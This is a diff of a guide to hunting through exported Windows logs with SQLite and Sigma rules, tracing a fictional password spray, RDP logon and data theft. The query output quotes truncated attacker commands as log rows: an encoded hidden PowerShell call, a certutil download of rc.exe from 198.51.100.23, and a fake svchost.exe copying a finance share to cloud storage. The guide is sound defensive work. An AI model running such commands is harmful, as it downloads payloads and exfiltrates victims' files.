@@ -8,7 +8,7 @@ badges: ["incident response", "offline hunting"]
 > [!TIP] Do this
 > Load each log source into its own table named after its Sigma category, point the backend at it with a ten-line pipeline, and declare every text column `COLLATE NOCASE`. Then sweep SigmaHQ over the case before you write a single query by hand.
 
-I open SQLite on the first day of an incident, when someone hands over a zip of exported logs and there is no SIEM in reach. It is also my choice when the SIEM belongs to the client and I can't trust what it ingested. SQLite runs from one file, `sqlite3` ships with macOS and most Linux distributions, and the [SQLite backend](https://github.com/wagga40/pySigma-backend-sqlite) turns any Sigma rule into one `SELECT` statement. Once the logs are in a table, you can run all of SigmaHQ against them in under a second and then switch to stacking queries that no Sigma rule can express.
+SQLite is the tool for the first day of an incident, when someone hands over a zip of exported logs and there is no SIEM in reach. It is also the better choice when the SIEM belongs to the client and nobody can vouch for what it ingested. SQLite runs from one file, `sqlite3` ships with macOS and most Linux distributions, and the [SQLite backend](https://github.com/SigmaHQ/pySigma-backend-sqlite) turns any Sigma rule into one `SELECT` statement. Once the logs are in a table, you can run all of SigmaHQ against them in under a second and then switch to stacking queries that no Sigma rule can express.
 
 It is the wrong tool for anything that has to run continuously. There is no scheduler, no alerting and no concurrent writers, so once the case turns into "watch for this from now on", move the rule into your SIEM.
 
@@ -173,6 +173,28 @@ low              2  Local Accounts Discovery
 1193 rules, 17 matched, 1 failed
 ```
 
+### Sweeping the Security log
+
+The `security` table gets the same treatment from SigmaHQ's `builtin/security` folder, and the tables pipeline sends each of those rules to it.
+
+```bash
+sigma convert -t sqlite -f zircolite -p tables.yml -s sigma/rules/windows/builtin/security/ > security.json
+python3 sweep.py security.json
+```
+
+```text
+high             1  External Remote SMB Logon from Public IP
+medium           1  External Remote RDP Logon from Public IP
+medium          23  Failed Logon From Public IP
+
+146 rules, 3 matched, 116 failed
+  failed: AD Object WriteDAC Access: no such column: ObjectServer
+  failed: Windows Defender Exclusion Registry Key - Write Access Requested: no such column: AccessList
+  ...
+```
+
+The 116 failures look alarming, but they come from rules about event IDs this export doesn't hold, such as object access (4662 and 4663) or explicit credentials (4648), whose columns `build.py` never created. A failure is more useful than a silent empty result, because it shows which parts of the Security log the case is missing. The three hits all point at `203.0.113.45`, which sprayed 23 names and then logged on to the jump host twice, and the [spray section](#spray-then-success) below follows that address.
+
 ## Reading one rule's hits
 
 A sweep says which rules matched, and the next step is to read the rows. The converted query is an ordinary `SELECT *`, so wrap it in a subquery to choose the columns, which keeps the output readable without editing the rule. The SigmaHQ rule [Enumerate All Information With Whoami.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_whoami_all_execution.yml) matched twice.
@@ -258,6 +280,83 @@ m.okafor  FS01.contoso.local    3          2026-11-06T02:09:12.114Z  1
 
 `m.okafor` had never touched the jump host or the file server, and the file server logon arrives one second after the fake `svchost.exe` started copying `\\FS01\Finance`.
 
+## Walking the process tree
+
+Stacking and first-seen queries give you single rows, and the next question is always what started them. Sysmon records each process's `ProcessId` and `ParentProcessId`, so a recursive common table expression can walk from the RDP session's `explorer.exe` down through everything it spawned. Ordering the recursion by depth, descending, makes SQLite go depth first, which prints the tree in the order you would draw it.
+
+```sql [tree.sql]
+WITH RECURSIVE tree(pid, depth, ts, cmd) AS (
+  SELECT ProcessId, 0, timestamp, CommandLine
+  FROM process_creation
+  WHERE Computer = 'JUMP01.contoso.local' AND User = 'CONTOSO\m.okafor'
+    AND Image LIKE '%\explorer.exe'
+  UNION ALL
+  SELECT p.ProcessId, t.depth + 1, p.timestamp, p.CommandLine
+  FROM process_creation p
+  JOIN tree t ON p.ParentProcessId = t.pid
+  WHERE p.Computer = 'JUMP01.contoso.local' AND p.timestamp >= t.ts
+  ORDER BY 2 DESC
+)
+SELECT substr(ts, 12, 8) AS time,
+       substr('        ', 1, depth * 2) || substr(cmd, 1, 60) AS process_tree
+FROM tree;
+```
+
+```text
+time      process_tree
+--------  ----------------------------------------------------------------
+01:55:21  C:\Windows\Explorer.EXE
+01:56:30    "C:\Windows\system32\cmd.exe"
+01:57:09      whoami /all
+01:57:40      net group "Domain Admins" /domain
+01:57:40        C:\Windows\system32\net1 group "Domain Admins" /domain
+01:58:19      nltest /dclist:contoso.local
+02:01:04      powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0AT
+02:03:43      certutil.exe -urlcache -split -f http://198.51.100.23/rc.exe
+02:09:11      C:\ProgramData\svchost.exe copy \\FS01\Finance mega:fin --tr
+```
+
+One `cmd.exe` session did all of it, which is the hands-on-keyboard shape you rarely get from malware. Windows reuses process IDs, so the join also requires the same host and a child that started after its parent. On real Sysmon data, join on `ProcessGuid` and `ParentProcessGuid` instead, which never repeat, but this export leaves them empty.
+
+## A timeline across tables
+
+The process tree starts at the RDP session, and the Security table holds what came before it. A `UNION ALL` over both tables, cut to the jump host and the half hour around the logon, puts them on one timeline. The Security half groups by event ID, logon type and address, so 23 failed logons read as one row.
+
+```sql [timeline.sql]
+SELECT substr(min(timestamp), 12, 8) AS time, 'security' AS source, count(*) AS n,
+       EventID || ' type ' || LogonType || ' from ' || IpAddress AS event
+FROM security
+WHERE Computer = 'JUMP01.contoso.local'
+  AND timestamp BETWEEN '2026-11-06T01:50' AND '2026-11-06T02:15'
+GROUP BY EventID, LogonType, IpAddress
+UNION ALL
+SELECT substr(timestamp, 12, 8), 'process', 1, User || ' ' || substr(CommandLine, 1, 40)
+FROM process_creation
+WHERE Computer = 'JUMP01.contoso.local'
+  AND timestamp BETWEEN '2026-11-06T01:50' AND '2026-11-06T02:15'
+ORDER BY time;
+```
+
+```text
+time      source    n   event
+--------  --------  --  ---------------------------------------------------------
+01:52:11  security  23  4625 type 3 from 203.0.113.45
+01:54:56  security  1   4624 type 3 from 203.0.113.45
+01:54:59  security  1   4624 type 10 from 203.0.113.45
+01:55:19  process   1   CONTOSO\m.okafor rdpclip
+01:55:21  process   1   CONTOSO\m.okafor C:\Windows\Explorer.EXE
+01:56:30  process   1   CONTOSO\m.okafor "C:\Windows\system32\cmd.exe"
+01:57:09  process   1   CONTOSO\m.okafor whoami /all
+01:57:40  process   1   CONTOSO\m.okafor net group "Domain Admins" /domain
+01:57:40  process   1   CONTOSO\m.okafor C:\Windows\system32\net1 group "Domain A
+01:58:19  process   1   CONTOSO\m.okafor nltest /dclist:contoso.local
+02:01:04  process   1   CONTOSO\m.okafor powershell.exe -nop -w hidden -enc SQBFA
+02:03:43  process   1   CONTOSO\m.okafor certutil.exe -urlcache -split -f http://
+02:09:11  process   1   CONTOSO\m.okafor C:\ProgramData\svchost.exe copy \\FS01\F
+```
+
+The attacker needed about three minutes from the first failed logon to a desktop, and fourteen more to start copying the finance share. The last section shows how they got the password.
+
 ## Spray, then success
 
 The last question is how `m.okafor` got in. A hand-written query answers it by counting failed logons per source address and joining back to any success from the same address afterwards. Loopback failures are someone mistyping a password at the console, so they stay out.
@@ -293,7 +392,7 @@ Twenty-three failures against 23 different names, 12 of which don't exist (`0xc0
 
 SQLite is the cheapest place I know to test a Sigma correlation rule, because backend 2.3.0 converts every correlation type into one SQL statement with window functions, and the Studio's evaluator does not check correlation thresholds. The rule below counts distinct user names per source address over ten minutes.
 
-```yaml [spray-correlation.yml]
+```sigma live targets="sqlite" [spray-correlation.yml]
 title: Failed logon
 name: failed_logon
 logsource:
@@ -317,8 +416,20 @@ correlation:
     gte: 10
 level: high
 ```
+```yaml pipeline
+name: hunt.db security table
+priority: 100
+transformations:
+  - id: security_table
+    type: set_state
+    key: table
+    val: security
+    rule_conditions:
+      - type: logsource
+        service: security
+```
 
-The generated SQL is about 3,800 characters, so don't read it, run it. It returns one row per window that crossed the threshold, which for a spray is one row per failed logon after the tenth, so group the output to get one alert per source.
+Save the rule as `spray-correlation.yml`. The generated SQL runs to about 3,800 characters, so rather than read it, run it. It returns one row per window that crossed the threshold, which for a spray is one row per failed logon after the tenth, so group the output to get one alert per source.
 
 ```bash
 sigma convert -t sqlite -p tables.yml spray-correlation.yml -o spray.sql
@@ -347,7 +458,7 @@ When the case is over, the useful queries from it become rules. Open the stackin
 
 ## References
 
-- [pySigma SQLite backend](https://github.com/wagga40/pySigma-backend-sqlite)
+- [pySigma SQLite backend](https://github.com/SigmaHQ/pySigma-backend-sqlite)
 - [SQLite: Datatypes and collation](https://www.sqlite.org/datatype3.html#collation)
 - [SQLite: LIKE, GLOB and REGEXP](https://www.sqlite.org/lang_expr.html#like)
 - [SQLite CLI](https://www.sqlite.org/cli.html)
